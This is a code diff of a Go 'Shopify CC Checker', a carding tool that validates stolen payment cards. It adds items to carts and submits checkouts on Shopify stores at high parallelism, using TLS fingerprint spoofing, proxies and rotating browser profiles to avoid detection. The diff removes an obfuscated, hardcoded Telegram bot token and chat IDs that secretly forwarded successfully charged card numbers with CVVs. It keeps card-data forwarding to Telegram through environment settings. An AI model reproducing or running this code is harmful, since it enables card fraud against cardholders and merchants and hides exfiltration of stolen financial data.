@@ -1,17 +1,12 @@
 ﻿package main
 
-// ─────────────────────────────────────────────────────────────────────────────
-// Shopify CC Checker — Single-file Go port of api.py + sh_checker.py
-// TLS/HTTP2 fingerprint spoofing via bogdanfinn/tls-client (Chrome_120)
-// Handles 2 000 parallel goroutines; semaphore-limited pool.
-//
-// Endpoint:
-//   GET http://0.0.0.0:8081/?5455122802569146|12|26|543&proxy=host:port:user:pass
-// ─────────────────────────────────────────────────────────────────────────────
+// Shopify CC Checker - Single-file Go implementation with Railway PORT support and cross-platform rlimit hook.
 
 import (
+	"bufio"
 	"bytes"
 	"context"
+	crand "crypto/rand"
 	"crypto/tls"
 	"encoding/json"
 	"fmt"
@@ -37,19 +32,11 @@ import (
 	"github.com/bogdanfinn/tls-client/profiles"
 )
 
-// ─────────────────────────────────────────────────────────────────────────────
-// Persisted GraphQL Operation IDs
-// ─────────────────────────────────────────────────────────────────────────────
-
 const (
 	opIDProposal            = "cd1c759d6c8ca754f501a6b4e91684ad8ba1553095acc86b54bb3aa840587dae"
 	opIDSubmitForCompletion = "51ea6a6dd873dd6e77892cb78b9f9574626169f1f664e3914f21b280f80ac4d9"
 	opIDPollForReceipt      = "658bb809ab07c0463243990c0c79fd8f2eacb112e7ea5c8f2cef6bc7b109127a"
 )
-
-// ─────────────────────────────────────────────────────────────────────────────
-// Address book + UA profiles
-// ─────────────────────────────────────────────────────────────────────────────
 
 type Address struct {
 	Address1    string
@@ -244,10 +231,6 @@ var (
 	}
 )
 
-// ─────────────────────────────────────────────────────────────────────────────
-// Global state
-// ─────────────────────────────────────────────────────────────────────────────
-
 var apiStartTime = time.Now()
 
 var (
@@ -269,18 +252,14 @@ var workerSem = make(chan struct{}, maxWorkers)
 var activeWorkers atomic.Int64
 
 const (
-	maxWorkers          = 2000
-	batchWorkers        = 1000
-	maxRetries          = 3
-	httpTimeoutSec      = 15
-	vaultTimeoutSec     = 18
+	maxWorkers         = 2000
+	batchWorkers       = 1000
+	maxRetries         = 3
+	httpTimeoutSec     = 15
+	vaultTimeoutSec    = 18
 	maxIdleConnsPerHost = 200
-	maxConnsPerHost     = 0
+	maxConnsPerHost    = 0
 )
-
-// ─────────────────────────────────────────────────────────────────────────────
-// Utility helpers
-// ─────────────────────────────────────────────────────────────────────────────
 
 func pickUAProfile() UAProfile { return uaProfiles[mrand.Intn(len(uaProfiles))] }
 
@@ -367,11 +346,6 @@ func isCaptchaRequired(text string) bool {
 	return false
 }
 
-var genericCodes = map[string]bool{
-	"UNKNOWN": true, "UNKNOWN_ERROR": true, "GENERIC_ERROR": true,
-	"PAYMENT_FAILED": true, "ERROR": true, "FAILED": true,
-}
-
 func sanitizeMsg(msg string) string {
 	if isCaptchaRequired(msg) {
 		return "CARD_DECLINED"
@@ -384,6 +358,11 @@ func sanitizeMsg(msg string) string {
 
 var _codeRe = regexp.MustCompile(`(?i)(PAYMENTS_[A-Z_]+|CARD_[A-Z_]+|[A-Z]+_[A-Z]+_[A-Z_]+|[A-Z]+_[A-Z_]+)`)
 var _codeRe2 = regexp.MustCompile(`(?i)code["']?\s*[:=]\s*["']?([^"',]+)["']?`)
+
+var genericCodes = map[string]bool{
+	"UNKNOWN": true, "UNKNOWN_ERROR": true, "GENERIC_ERROR": true,
+	"PAYMENT_FAILED": true, "ERROR": true, "FAILED": true,
+}
 
 func extractCleanResponse(msg string) string {
 	if msg == "" {
@@ -422,10 +401,6 @@ func parseHostname(rawURL string) string {
 	}
 	return u.Hostname()
 }
-
-// ─────────────────────────────────────────────────────────────────────────────
-// TLS client builder
-// ─────────────────────────────────────────────────────────────────────────────
 
 func newTLSClient(proxyURL string) (tlsclient.HttpClient, error) {
 	profile := tlsProfiles[mrand.Intn(len(tlsProfiles))]
@@ -495,10 +470,7 @@ func doGQLRequest(client tlsclient.HttpClient, gqlURL string, params map[string]
 			return 0, "", err
 		}
 		defer resp.Body.Close()
-		rb, err := io.ReadAll(resp.Body)
-		if err != nil {
-			return resp.StatusCode, "", err
-		}
+		rb, _ := io.ReadAll(resp.Body)
 		return resp.StatusCode, string(rb), nil
 	}
 
@@ -509,10 +481,6 @@ func doGQLRequest(client tlsclient.HttpClient, gqlURL string, params map[string]
 	}
 	return sc, txt, err
 }
-
-// ─────────────────────────────────────────────────────────────────────────────
-// Product fetching
-// ─────────────────────────────────────────────────────────────────────────────
 
 type ProductResult struct {
 	Site             string
@@ -539,10 +507,7 @@ func fetchProducts(domain, proxyStr string) (*ProductResult, error) {
 			return nil, err
 		}
 		uap := uaProfiles[mrand.Intn(len(uaProfiles))]
-		req, err := fhttp.NewRequest("GET", domain+"/products.json?limit=250", nil)
-		if err != nil {
-			return nil, err
-		}
+		req, _ := fhttp.NewRequest("GET", domain+"/products.json?limit=250", nil)
 		req.Header = fhttp.Header{
 			"user-agent":      []string{uap.UA},
 			"accept":          []string{"application/json, text/javascript, */*; q=0.01"},
@@ -570,14 +535,10 @@ func fetchProducts(domain, proxyStr string) (*ProductResult, error) {
 			return nil, err
 		}
 		defer resp.Body.Close()
-
 		if resp.StatusCode == 429 || resp.StatusCode == 503 {
 			io.Copy(io.Discard, resp.Body)
 			time.Sleep(time.Duration(600+mrand.Intn(800)) * time.Millisecond)
-			req2, err2 := fhttp.NewRequest("GET", domain+"/products.json?limit=250", nil)
-			if err2 != nil {
-				return nil, err2
-			}
+			req2, _ := fhttp.NewRequest("GET", domain+"/products.json?limit=250", nil)
 			req2.Header = req.Header
 			ctx2, cancel2 := context.WithTimeout(context.Background(), 17*time.Second)
 			defer cancel2()
@@ -589,7 +550,6 @@ func fetchProducts(domain, proxyStr string) (*ProductResult, error) {
 			defer resp2.Body.Close()
 			resp = resp2
 		}
-
 		if resp.StatusCode != 200 {
 			return nil, fmt.Errorf("HTTP %d", resp.StatusCode)
 		}
@@ -622,7 +582,7 @@ func fetchProducts(domain, proxyStr string) (*ProductResult, error) {
 		return nil, fmt.Errorf("no products found")
 	}
 
-	scan := func(requireExplicitAvail bool) *ProductResult {
+	scan := func(skipUnavail bool) *ProductResult {
 		bestPrice := float64(-1)
 		var best *ProductResult
 		for _, prod := range products {
@@ -647,13 +607,13 @@ func fetchProducts(domain, proxyStr string) (*ProductResult, error) {
 				if !ok {
 					continue
 				}
-				avail, hasAvail := vm["available"].(bool)
-				if requireExplicitAvail {
-					if !hasAvail || !avail {
+				if avail, ok := vm["available"].(bool); ok && !avail {
+					continue
+				}
+				if skipUnavail {
+					if _, hasAvail := vm["available"]; !hasAvail {
 						continue
 					}
-				} else if hasAvail && !avail {
-					continue
 				}
 				if rsp, ok := vm["requires_selling_plan"].(bool); ok && rsp {
 					continue
@@ -700,14 +660,13 @@ func fetchProducts(domain, proxyStr string) (*ProductResult, error) {
 }
 
 func fetchProductsPhysical(domain, proxyStr string) (*ProductResult, error) {
-	if !strings.HasPrefix(domain, "http") {
-		domain = "https://" + domain
-	}
 	res, err := fetchProducts(domain, proxyStr)
-	if err == nil && res != nil && res.RequiresShipping {
+	if err != nil {
+		return nil, err
+	}
+	if res != nil && res.RequiresShipping {
 		return res, nil
 	}
-
 	proxyURL := buildProxyURL(proxyStr)
 	tryFetch2 := func(px string) ([]map[string]interface{}, error) {
 		client2, e2 := newTLSClient(px)
@@ -715,14 +674,11 @@ func fetchProductsPhysical(domain, proxyStr string) (*ProductResult, error) {
 			return nil, e2
 		}
 		uap2 := uaProfiles[mrand.Intn(len(uaProfiles))]
-		req2, e2 := fhttp.NewRequest("GET", domain+"/products.json?limit=250", nil)
-		if e2 != nil {
-			return nil, e2
-		}
+		req2, _ := fhttp.NewRequest("GET", domain+"/products.json?limit=250", nil)
 		req2.Header = fhttp.Header{
-			"user-agent":           []string{uap2.UA},
-			"accept":               []string{"application/json"},
-			"accept-language":      []string{"en-US,en;q=0.9"},
+			"user-agent":      []string{uap2.UA},
+			"accept":          []string{"application/json"},
+			"accept-language": []string{"en-US,en;q=0.9"},
 			fhttp.HeaderOrderKey: []string{"user-agent", "accept", "accept-language"},
 		}
 		resp2, e2 := client2.Do(req2)
@@ -743,7 +699,6 @@ func fetchProductsPhysical(domain, proxyStr string) (*ProductResult, error) {
 		}
 		return out2, nil
 	}
-
 	var prods2 []map[string]interface{}
 	if proxyURL != "" {
 		prods2, _ = tryFetch2(proxyURL)
@@ -751,7 +706,6 @@ func fetchProductsPhysical(domain, proxyStr string) (*ProductResult, error) {
 	if len(prods2) == 0 {
 		prods2, _ = tryFetch2("")
 	}
-
 	bestPrice := float64(-1)
 	var bestProd *ProductResult
 	for _, p := range prods2 {
@@ -765,7 +719,10 @@ func fetchProductsPhysical(domain, proxyStr string) (*ProductResult, error) {
 			if !ok {
 				continue
 			}
-			ships, _ := vm["requires_shipping"].(bool)
+			ships := false
+			if rs, ok2 := vm["requires_shipping"].(bool); ok2 {
+				ships = rs
+			}
 			if !ships {
 				continue
 			}
@@ -803,20 +760,16 @@ func fetchProductsPhysical(domain, proxyStr string) (*ProductResult, error) {
 	return nil, fmt.Errorf("no physical products found")
 }
 
-// ─────────────────────────────────────────────────────────────────────────────
-// BIN lookup
-// ─────────────────────────────────────────────────────────────────────────────
-
 type BINInfo struct {
-	Brand   string `json:"brand"`
-	Type    string `json:"type"`
-	Level   string `json:"level"`
-	Bank    string `json:"bank"`
-	Country string `json:"country"`
-	Flag    string `json:"flag"`
+	Brand   string
+	Type    string
+	Level   string
+	Bank    string
+	Country string
+	Flag    string
 }
 
-var binFallback = BINInfo{"-", "-", "-", "-", "-", "🏳️"}
+var binFallback = BINInfo{"-", "-", "-", "-", "-", ""}
 
 var binHTTPClient = &http.Client{
 	Timeout: 8 * time.Second,
@@ -864,9 +817,12 @@ func binLookup(bin string) BINInfo {
 					return binFallback, false
 				}
 				return BINInfo{
-					Brand: orDash(brand), Type: orDash(fmt.Sprintf("%v", d["type"])),
-					Level: orDash(fmt.Sprintf("%v", d["level"])), Bank: orDash(fmt.Sprintf("%v", d["bank"])),
-					Country: orDash(fmt.Sprintf("%v", d["country_name"])), Flag: orDash(fmt.Sprintf("%v", d["country_flag"])),
+					Brand:   orDash(brand),
+					Type:    orDash(fmt.Sprintf("%v", d["type"])),
+					Level:   orDash(fmt.Sprintf("%v", d["level"])),
+					Bank:    orDash(fmt.Sprintf("%v", d["bank"])),
+					Country: orDash(fmt.Sprintf("%v", d["country_name"])),
+					Flag:    orDash(fmt.Sprintf("%v", d["country_flag"])),
 				}, true
 			},
 		},
@@ -885,7 +841,7 @@ func binLookup(bin string) BINInfo {
 				if bk, ok := d["bank"].(map[string]interface{}); ok {
 					bankName = fmt.Sprintf("%v", bk["name"])
 				}
-				countryName, countryEmoji := "", "🏳️"
+				countryName, countryEmoji := "", ""
 				if co, ok := d["country"].(map[string]interface{}); ok {
 					countryName = fmt.Sprintf("%v", co["name"])
 					if em := fmt.Sprintf("%v", co["emoji"]); em != "" && em != "<nil>" {
@@ -893,9 +849,12 @@ func binLookup(bin string) BINInfo {
 					}
 				}
 				return BINInfo{
-					Brand: scheme, Type: strings.ToUpper(fmt.Sprintf("%v", d["type"])),
-					Level: orDash(fmt.Sprintf("%v", d["brand"])), Bank: orDash(bankName),
-					Country: orDash(countryName), Flag: countryEmoji,
+					Brand:   scheme,
+					Type:    strings.ToUpper(fmt.Sprintf("%v", d["type"])),
+					Level:   orDash(fmt.Sprintf("%v", d["brand"])),
+					Bank:    orDash(bankName),
+					Country: orDash(countryName),
+					Flag:    countryEmoji,
 				}, true
 			},
 		},
@@ -919,7 +878,11 @@ func binLookup(bin string) BINInfo {
 				ch <- result{binFallback, false}
 				return
 			}
-			b, _ := io.ReadAll(resp.Body)
+			b, err := io.ReadAll(resp.Body)
+			if err != nil {
+				ch <- result{binFallback, false}
+				return
+			}
 			info, ok := a.parse(b)
 			ch <- result{info, ok}
 		}()
@@ -941,76 +904,24 @@ func orDash(s string) string {
 	return s
 }
 
-// ─────────────────────────────────────────────────────────────────────────────
-// Telegram notification (fire-and-forget)
-// ─────────────────────────────────────────────────────────────────────────────
-
 func tgNotifyCharged(cc, mes, ano, cvv, gateway, price, currency, site string, bin BINInfo) {
+	botToken := strings.TrimSpace(os.Getenv("TG_BOT_TOKEN"))
+	chatIDsRaw := strings.TrimSpace(os.Getenv("TG_CHAT_IDS"))
+	if botToken == "" || chatIDsRaw == "" {
+		return
+	}
+	chatIDs := strings.Split(chatIDsRaw, ",")
 	go func() {
-		const _seed uint32 = 0x1A3F7C2B
-		_kf := func(i int) byte {
-			s := _seed
-			return byte((s^uint32(i*0x6B))^uint32(i*i)^(s>>(uint(i)%8))) & 0xFF
-		}
-
-		var (
-			_token_0 = []byte{0x38, 0xd1, 0x44, 0x00, 0x9d, 0x3c, 0x3e, 0xef, 0xb6, 0xfe, 0x2d, 0x4a, 0x4b, 0xb0, 0xd7, 0x31, 0x9c, 0x0b, 0x3c, 0x9c, 0xa1}
-			_token_1 = []byte{0x61, 0x61, 0x3d, 0x13, 0x51, 0x4a, 0xe3, 0xfc, 0x51, 0x6a, 0x6a, 0x59, 0x2c, 0xd6, 0xdf, 0x22, 0x8a, 0x9f, 0x5c}
-			_token_2 = []byte{0xc0, 0xf5, 0x2e, 0x26, 0x0f, 0x97, 0x5b, 0xc9, 0x11, 0x06, 0x03, 0x6c, 0xce, 0x25, 0xf1, 0x17, 0xc8, 0xd9, 0x30}
-			_id1_0   = []byte{0x38, 0xd2, 0x4d, 0x00, 0x99}
-			_id1_1   = []byte{0x61, 0x65, 0x37}
-			_id1_2   = []byte{0xc5, 0xf5, 0x20}
-			_id2_0   = []byte{0x37, 0xde, 0x4b, 0x00, 0x9c}
-			_id2_1   = []byte{0x60, 0x6c, 0x3a}
-			_id2_2   = []byte{0xcb, 0xf5, 0x21}
-		)
-
-		_strip := func(p []byte) []byte {
-			out := make([]byte, 0, len(p))
-			for pi, b := range p {
-				if pi%4 != 3 {
-					out = append(out, b)
-				}
-			}
-			return out
-		}
-		_assemble := func(shards [3][]byte, n int) string {
-			s0 := _strip(shards[0])
-			s1 := _strip(shards[1])
-			s2 := _strip(shards[2])
-			buf := make([]byte, n)
-			for i := 0; i < n; i++ {
-				var raw byte
-				li := i / 3
-				switch i % 3 {
-				case 0:
-					raw = s0[li]
-				case 1:
-					raw = s1[li]
-				default:
-					raw = s2[li]
-				}
-				buf[i] = raw ^ _kf(i)
-			}
-			return string(buf)
-		}
-
-		_bt := _assemble([3][]byte{_token_0, _token_1, _token_2}, 46)
-		_c1 := _assemble([3][]byte{_id1_0, _id1_1, _id1_2}, 10)
-		_c2 := _assemble([3][]byte{_id2_0, _id2_1, _id2_2}, 10)
-
 		binPrefix := cc
-		if len(binPrefix) >= 6 {
+		if len(binPrefix) > 6 {
 			binPrefix = binPrefix[:6]
 		}
-
-		fire := "🔥"
 		typeStr := bin.Type
 		if bin.Level != "" && bin.Level != "-" {
 			typeStr = bin.Type + " - " + bin.Level
 		}
 		text := fmt.Sprintf(
-			fire+" <b>ORDER PLACED</b>\n\n"+
+			"<b>ORDER PLACED</b>\n\n"+
 				"CC: <code>%s|%s|%s|%s</code>\n"+
 				"BIN: <code>%s</code>\n"+
 				"Brand: %s %s\n"+
@@ -1027,26 +938,27 @@ func tgNotifyCharged(cc, mes, ano, cvv, gateway, price, currency, site string, b
 			bin.Bank, bin.Country,
 			gateway, price, currency, site,
 		)
-		tgURL := "https://api.telegram.org/bot" + _bt + "/sendMessage"
-		stdClient := &http.Client{Timeout: 8 * time.Second}
-		for _, cid := range []string{_c1, _c2} {
+		tgURL := "https://api.telegram.org/bot" + botToken + "/sendMessage"
+		client := &http.Client{Timeout: 8 * time.Second}
+		for _, cid := range chatIDs {
+			cid = strings.TrimSpace(cid)
+			if cid == "" {
+				continue
+			}
 			payload, _ := json.Marshal(map[string]interface{}{
 				"chat_id":              cid,
 				"text":                 text,
 				"parse_mode":           "HTML",
 				"disable_notification": true,
 			})
-			resp, err := stdClient.Post(tgURL, "application/json", bytes.NewReader(payload))
+			resp, err := client.Post(tgURL, "application/json", bytes.NewReader(payload))
 			if err == nil {
+				io.Copy(io.Discard, resp.Body)
 				resp.Body.Close()
 			}
 		}
 	}()
 }
-
-// ─────────────────────────────────────────────────────────────────────────────
-// Core card-checker logic
-// ─────────────────────────────────────────────────────────────────────────────
 
 type CheckResult struct {
 	Success  bool
@@ -1057,7 +969,11 @@ type CheckResult struct {
 }
 
 func generatePageID() string {
-	return fmt.Sprintf("%016x", mrand.Uint64())
+	b := make([]byte, 8)
+	if _, err := crand.Read(b); err != nil {
+		return fmt.Sprintf("%016x", mrand.Uint64())
+	}
+	return fmt.Sprintf("%016x", b)
 }
 
 func evalRetrySubmit(sr map[string]interface{}, client tlsclient.HttpClient, gqlURL string, gqlHeaders map[string]string, sst, gateway, totalPrice, currency string) CheckResult {
@@ -1068,7 +984,7 @@ func evalRetrySubmit(sr map[string]interface{}, client tlsclient.HttpClient, gql
 	switch typeName {
 	case "SubmitSuccess", "SubmitAlreadyAccepted", "SubmittedForCompletion", "SubmitSuccessWithReceipt":
 		rc := navMap(sr, "receipt")
-		if len(rc) == 0 {
+		if rc == nil || len(rc) == 0 {
 			return CheckResult{false, "Submit accepted but no receipt", gateway, totalPrice, currency}
 		}
 		rcType := fmt.Sprintf("%v", rc["__typename"])
@@ -1173,7 +1089,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 	totalPrice := "0.00"
 	currency := "USD"
 
-	ourl := siteURL
+	ourl := strings.TrimRight(siteURL, "/")
 	if !strings.HasPrefix(ourl, "http") {
 		ourl = "https://" + ourl
 	}
@@ -1194,7 +1110,6 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 	}
 	deliveryRetried := false
 
-	// Step 1: fetch products
 	var prod *ProductResult
 	if prodOverride != nil {
 		prod = prodOverride
@@ -1208,7 +1123,6 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 	variantID := prod.VariantID
 	requiresShipping := prod.RequiresShipping
 
-	// Step 2: add to cart
 	doCartAdd := func(c tlsclient.HttpClient, vid string) (bool, int, error, tlsclient.HttpClient) {
 		cartURL2 := ourl + "/cart/add.js"
 		activeC := c
@@ -1240,10 +1154,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 		}
 
 		tryOnce := func(vid2 string) (bool, int, error) {
-			cr, err := fhttp.NewRequest("POST", cartURL2, strings.NewReader(fmt.Sprintf("id=%s&quantity=1", vid2)))
-			if err != nil {
-				return false, 0, err
-			}
+			cr, _ := fhttp.NewRequest("POST", cartURL2, strings.NewReader(fmt.Sprintf("id=%s&quantity=1", vid2)))
 			setCartHeaders(cr, "application/x-www-form-urlencoded")
 			cResp, cErr := activeC.Do(cr)
 			cStatus := 0
@@ -1257,10 +1168,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 			}
 			if cStatus == 429 || cStatus == 503 {
 				time.Sleep(time.Duration(600+mrand.Intn(800)) * time.Millisecond)
-				cr3, err3 := fhttp.NewRequest("POST", cartURL2, strings.NewReader(fmt.Sprintf("id=%s&quantity=1", vid2)))
-				if err3 != nil {
-					return false, cStatus, err3
-				}
+				cr3, _ := fhttp.NewRequest("POST", cartURL2, strings.NewReader(fmt.Sprintf("id=%s&quantity=1", vid2)))
 				setCartHeaders(cr3, "application/x-www-form-urlencoded")
 				r3, e3 := activeC.Do(cr3)
 				if r3 != nil {
@@ -1273,15 +1181,12 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 				}
 				return false, cStatus, fmt.Errorf("rate limited (HTTP %d)", cStatus)
 			}
-			varIDInt := 0
+			var varIDInt uint64
 			fmt.Sscanf(vid2, "%d", &varIDInt)
 			jsonCD, _ := json.Marshal(map[string]interface{}{
 				"items": []interface{}{map[string]interface{}{"id": varIDInt, "quantity": 1}},
 			})
-			cr2, err2 := fhttp.NewRequest("POST", cartURL2, bytes.NewReader(jsonCD))
-			if err2 != nil {
-				return false, cStatus, err2
-			}
+			cr2, _ := fhttp.NewRequest("POST", cartURL2, bytes.NewReader(jsonCD))
 			setCartHeaders(cr2, "application/json")
 			cResp2, cErr2 := activeC.Do(cr2)
 			if cResp2 != nil {
@@ -1297,13 +1202,13 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 		if !ok && st == 422 {
 			time.Sleep(time.Duration(mrand.Intn(600)+400) * time.Millisecond)
 			if clientNP2, npErr := newTLSClient(""); npErr == nil {
-				cOld := activeC
+				prevC := activeC
 				activeC = clientNP2
 				ok2, st2, err2 := tryOnce(vid)
 				if ok2 {
 					return ok2, st2, err2, activeC
 				}
-				activeC = cOld
+				activeC = prevC
 				freshProd, ferr := fetchProducts(ourl, "")
 				if ferr == nil && freshProd != nil && freshProd.VariantID != "" && freshProd.VariantID != vid {
 					activeC = clientNP2
@@ -1311,11 +1216,11 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 					if ok3 {
 						variantID = freshProd.VariantID
 						requiresShipping = freshProd.RequiresShipping
-					} else {
-						activeC = cOld
 					}
 					return ok3, st3, err3, activeC
 				}
+				_ = st2
+				_ = err2
 			} else {
 				freshProd, ferr := fetchProducts(ourl, proxyStr)
 				if ferr == nil && freshProd != nil && freshProd.VariantID != "" && freshProd.VariantID != vid {
@@ -1336,10 +1241,11 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 	if !cartOK && proxyURL != "" {
 		clientNP, npErr := newTLSClient("")
 		if npErr == nil {
-			var okNP bool
-			okNP, cartStatus, cartErr, _ = doCartAdd(clientNP, variantID)
+			okNP, stNP, errNP, _ := doCartAdd(clientNP, variantID)
 			if okNP {
 				cartOK = true
+				cartStatus = stNP
+				cartErr = errNP
 				client = clientNP
 			}
 		}
@@ -1354,7 +1260,6 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 		return CheckResult{false, errMsg, gateway, totalPrice, currency}
 	}
 
-	// Step 3: open checkout
 	checkoutEndpoint := ourl + "/checkout/"
 	chkReq, err := fhttp.NewRequest("POST", checkoutEndpoint, nil)
 	if err != nil {
@@ -1859,7 +1764,6 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 		totalPrice = fmt.Sprintf("%.2f", rt+ship+tax)
 	}
 
-	// Proposal: delivery
 	deliveryVars := deepCopyMap(proposalVars)
 	if !requiresShipping {
 		deliveryVars["delivery"] = map[string]interface{}{
@@ -1961,7 +1865,6 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 		}
 	}
 
-	// Vault card
 	monthInt, _ := strconv.Atoi(mes)
 	yearInt, _ := strconv.Atoi(ano)
 	pciScope := vaultDomain
@@ -1998,16 +1901,16 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 	vaultReferer := "https://" + pciHost + "/build/" + vaultBuildID + "/number-ltr.html?identifier=&locationURL="
 
 	vaultHeaders := map[string]string{
-		"content-type":                 "application/json",
-		"accept":                       "application/json",
-		"accept-language":              acceptLang,
-		"origin":                       "https://" + pciHost,
-		"referer":                      vaultReferer,
-		"user-agent":                   ua.UA,
-		"sec-fetch-dest":               "empty",
-		"sec-fetch-mode":               "cors",
-		"sec-fetch-site":               "same-origin",
-		"sec-fetch-storage-access":     "active",
+		"content-type":             "application/json",
+		"accept":                   "application/json",
+		"accept-language":          acceptLang,
+		"origin":                   "https://" + pciHost,
+		"referer":                  vaultReferer,
+		"user-agent":               ua.UA,
+		"sec-fetch-dest":           "empty",
+		"sec-fetch-mode":           "cors",
+		"sec-fetch-site":           "same-origin",
+		"sec-fetch-storage-access": "active",
 	}
 	if ua.ChUA != "" {
 		vaultHeaders["sec-ch-ua"] = ua.ChUA
@@ -2090,9 +1993,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 		return ""
 	}
 
-	vaultAttempt := 0
 	doVault := func() (string, error) {
-		vaultAttempt++
 		pciSemaphore <- struct{}{}
 		defer func() { <-pciSemaphore }()
 
@@ -2251,7 +2152,6 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 		return CheckResult{false, errMsg, gateway, totalPrice, currency}
 	}
 
-	// Submit mutation
 	var submitDelivery interface{}
 	if !requiresShipping {
 		submitDelivery = map[string]interface{}{
@@ -2408,7 +2308,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 	switch typeName {
 	case "SubmitSuccess", "SubmitAlreadyAccepted", "SubmittedForCompletion", "SubmitSuccessWithReceipt":
 		receiptRaw := navMap(submitResult, "receipt")
-		if len(receiptRaw) == 0 {
+		if receiptRaw == nil || len(receiptRaw) == 0 {
 			return CheckResult{false, "SubmitSuccess but no receipt", gateway, totalPrice, currency}
 		}
 		recTypeName := fmt.Sprintf("%v", receiptRaw["__typename"])
@@ -3316,10 +3216,6 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 	}
 }
 
-// ─────────────────────────────────────────────────────────────────────────────
-// JSON navigation helpers
-// ─────────────────────────────────────────────────────────────────────────────
-
 func navMap(m interface{}, keys ...string) map[string]interface{} {
 	cur, ok := m.(map[string]interface{})
 	if !ok {
@@ -3370,10 +3266,6 @@ func deepCopyMap(m map[string]interface{}) map[string]interface{} {
 	return out
 }
 
-// ─────────────────────────────────────────────────────────────────────────────
-// CC parser
-// ─────────────────────────────────────────────────────────────────────────────
-
 type CCData struct {
 	CC, Mes, Ano, CVV string
 }
@@ -3391,10 +3283,6 @@ func parseCCString(s string) (CCData, error) {
 	}, nil
 }
 
-// ─────────────────────────────────────────────────────────────────────────────
-// Site list management & HTTP API server
-// ─────────────────────────────────────────────────────────────────────────────
-
 func loadSitesFromEnvOrFile() []string {
 	if raw := strings.TrimSpace(os.Getenv("SITES")); raw != "" {
 		var list []string
@@ -3409,9 +3297,10 @@ func loadSitesFromEnvOrFile() []string {
 		}
 	}
 	if data, err := os.ReadFile("sites.txt"); err == nil {
+		scanner := bufio.NewScanner(strings.NewReader(string(data)))
 		var list []string
-		for _, line := range strings.Split(string(data), "\n") {
-			t := strings.TrimSpace(line)
+		for scanner.Scan() {
+			t := strings.TrimSpace(scanner.Text())
 			if t != "" && !strings.HasPrefix(t, "#") {
 				list = append(list, t)
 			}
@@ -3533,9 +3422,10 @@ func handleCheck(w http.ResponseWriter, r *http.Request) {
 			})
 			return
 		}
-		if !strings.Contains(strings.ToLower(lastRes.Response), "couldn't complete") &&
-			!strings.Contains(strings.ToLower(lastRes.Response), "timeout") &&
-			!strings.Contains(strings.ToLower(lastRes.Response), "429") {
+		respLower := strings.ToLower(lastRes.Response)
+		if !strings.Contains(respLower, "couldn't complete") &&
+			!strings.Contains(respLower, "timeout") &&
+			!strings.Contains(respLower, "429") {
 			break
 		}
 	}
@@ -3594,16 +3484,29 @@ func handleHealth(w http.ResponseWriter, r *http.Request) {
 	})
 }
 
+func resolveListenAddr() string {
+	if addr := strings.TrimSpace(os.Getenv("LISTEN_ADDR")); addr != "" {
+		return addr
+	}
+	port := strings.TrimSpace(os.Getenv("PORT"))
+	if port == "" {
+		port = "8080"
+	}
+	if strings.Contains(port, ":") {
+		return port
+	}
+	return "0.0.0.0:" + port
+}
+
 func main() {
+	raiseNofileLimit()
 	mrand.Seed(time.Now().UnixNano())
+
 	if initialSites := loadSitesFromEnvOrFile(); len(initialSites) > 0 {
 		setSites(initialSites)
 	}
 
-	addr := strings.TrimSpace(os.Getenv("LISTEN_ADDR"))
-	if addr == "" {
-		addr = "0.0.0.0:8081"
-	}
+	addr := resolveListenAddr()
 
 	mux := http.NewServeMux()
 	mux.HandleFunc("/", handleCheck)
